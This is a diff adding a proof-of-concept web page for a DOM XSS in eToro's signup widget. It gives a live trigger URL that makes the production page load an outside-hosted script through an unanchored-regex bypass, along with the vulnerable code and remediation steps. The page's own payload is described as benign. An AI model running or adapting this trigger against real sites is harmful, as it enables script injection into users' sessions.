@@ -1,0 +1,142 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>eToro qa_regscript XSS — trigger</title>
+  <meta name="description" content="Live trigger for the verified DOM XSS on go.etoro.com via qa_regscript.">
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+  <header class="site-header">
+    <div class="wrap">
+      <div class="brand">dylan1501<span>/</span>security</div>
+      <nav><a href="#how">How it works</a><a href="#fix">Fix</a></nav>
+    </div>
+  </header>
+
+  <main class="wrap">
+    <section class="hero">
+      <div class="eyebrow">Live trigger · eToro</div>
+      <h1>DOM XSS via <code>qa_regscript</code> on <span style="white-space:nowrap">go.etoro.com</span></h1>
+      <p class="lede">
+        The payload is a static file on this GitHub Pages site. The vulnerable regex
+        only checks for the substring <code>https://testenv-&lt;n&gt;-&lt;n&gt;.assets</code>
+        anywhere in the value — so a query-string parameter can satisfy it while the
+        browser still loads the script from GitHub Pages.
+      </p>
+
+      <div class="badges">
+        <span class="badge sev">Medium · CVSS 6.1</span>
+        <span class="badge ok">Verified live</span>
+        <span class="badge">No account required</span>
+        <span class="badge">Valid TLS · no browser flags</span>
+      </div>
+
+      <div class="actions">
+        <a class="btn primary" id="trigger" target="_blank" rel="noopener"
+           href="https://go.etoro.com/en/widget-general/signup?arrayCulture=en-gb&amp;widgetSize=660x660&amp;qa_regscript=https%3A%2F%2Fdylan1501.github.io%2Fpayload.js%3Fx%3Dhttps%3A%2F%2Ftestenv-1-2.assets">
+          Trigger XSS on go.etoro.com →
+        </a>
+        <button class="btn" id="copy" type="button">Copy trigger URL</button>
+      </div>
+      <p class="kicker" id="copy-status" aria-live="polite"></p>
+    </section>
+
+    <section class="grid" aria-label="At a glance">
+      <div class="card">
+        <h3>Asset</h3>
+        <div class="value">go.etoro.com</div>
+        <div class="sub">/en/widget-general/signup</div>
+      </div>
+      <div class="card">
+        <h3>Parameter</h3>
+        <div class="value"><code>qa_regscript</code></div>
+        <div class="sub">Query string, URL-decoded by Angular</div>
+      </div>
+      <div class="card">
+        <h3>Payload</h3>
+        <div class="value"><code>payload.js</code></div>
+        <div class="sub">GitHub Pages, valid TLS</div>
+      </div>
+      <div class="card">
+        <h3>Bypass</h3>
+        <div class="value">Query substring</div>
+        <div class="sub">Regex is not anchored to the host</div>
+      </div>
+    </section>
+
+    <h2>Trigger URL</h2>
+    <pre><code id="trigger-url">https://go.etoro.com/en/widget-general/signup?arrayCulture=en-gb&amp;widgetSize=660x660&amp;qa_regscript=https%3A%2F%2Fdylan1501.github.io%2Fpayload.js%3Fx%3Dhttps%3A%2F%2Ftestenv-1-2.assets</code></pre>
+    <p>Open it in a normal browser. No flags, no local server, no account.</p>
+
+    <h2 id="how">How the bypass works</h2>
+    <ol>
+      <li>The page reads <code>qa_regscript</code> and checks it with <code>/http(s)?:\/\/testenv-\d+-\d+\.assets/</code>.</li>
+      <li>The value is <code>https://dylan1501.github.io/payload.js?x=https://testenv-1-2.assets</code>.</li>
+      <li>The regex finds <code>https://testenv-1-2.assets</code> inside the query string.</li>
+      <li>The page appends <code>/latest/js/embed/sign-up.js</code> and injects the result as a script.</li>
+      <li>The browser requests <code>/payload.js</code> from GitHub Pages and executes it on <code>go.etoro.com</code>.</li>
+    </ol>
+
+    <pre><code>qa_regscript = https://dylan1501.github.io/payload.js?x=https://testenv-1-2.assets
+src          = qa_regscript + "/latest/js/embed/sign-up.js"
+             = https://dylan1501.github.io/payload.js?x=https://testenv-1-2.assets/latest/js/embed/sign-up.js
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^  ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+               actual request: /payload.js            regex match: https://testenv-1-2.assets</code></pre>
+
+    <h2>Vulnerable check</h2>
+    <pre><code>return "" != x
+    &amp;&amp; /http(s)?:\/\/testenv-\d+-\d+\.assets/.test(x)
+    &amp;&amp; (n = x + "/latest/js/embed/sign-up.js"),</code></pre>
+    <p>
+      The regex is unanchored and the value is concatenated directly into
+      <code>script.src</code>. It never parses the URL or compares the hostname.
+    </p>
+
+    <h2>Expected result</h2>
+    <ul>
+      <li>Alert: <code>XSS on https://go.etoro.com</code>.</li>
+      <li>Red banner at the top of the page.</li>
+      <li>Console: <code>XSS_EXEC https://go.etoro.com https://dylan1501.github.io/payload.js?x=https://testenv-1-2.assets/latest/js/embed/sign-up.js</code>.</li>
+      <li>DOM: <code>data-xss="1"</code>, <code>window.__xss === true</code>.</li>
+    </ul>
+
+    <h2>Control</h2>
+    <p>Without <code>qa_regscript</code>, the page loads the legitimate CDN script and none of the markers appear:</p>
+    <pre><code>https://go.etoro.com/en/widget-general/signup?arrayCulture=en-gb&amp;widgetSize=660x660</code></pre>
+
+    <h2 id="fix">Remediation</h2>
+    <ol>
+      <li>Remove <code>qa_regscript</code> from production, or gate it behind staff/build flags.</li>
+      <li>Parse with <code>new URL()</code>, require <code>https:</code>, and compare <code>hostname</code> to an exact allow-list.</li>
+      <li>Anchor the regex and reject <code>@</code>, <code>?</code>, <code>#</code> and path segments in the host portion.</li>
+      <li>Add a CSP <code>script-src</code> allow-list (or nonce/hash) as defense in depth.</li>
+    </ol>
+
+    <div class="note">
+      Authorized security testing only. The payload is benign: alert, DOM marker and
+      console line. No customer account or customer data is used.
+    </div>
+  </main>
+
+  <footer>
+    <div class="wrap">2026-12-04 · dylan1501</div>
+  </footer>
+
+  <script>
+    const trigger = document.getElementById('trigger');
+    const copyBtn = document.getElementById('copy');
+    const status = document.getElementById('copy-status');
+
+    copyBtn.addEventListener('click', async () => {
+      try {
+        await navigator.clipboard.writeText(trigger.href);
+        status.textContent = 'Trigger URL copied.';
+      } catch {
+        status.textContent = 'Copy failed — select the URL above.';
+      }
+    });
+  </script>
+</body>
+</html>
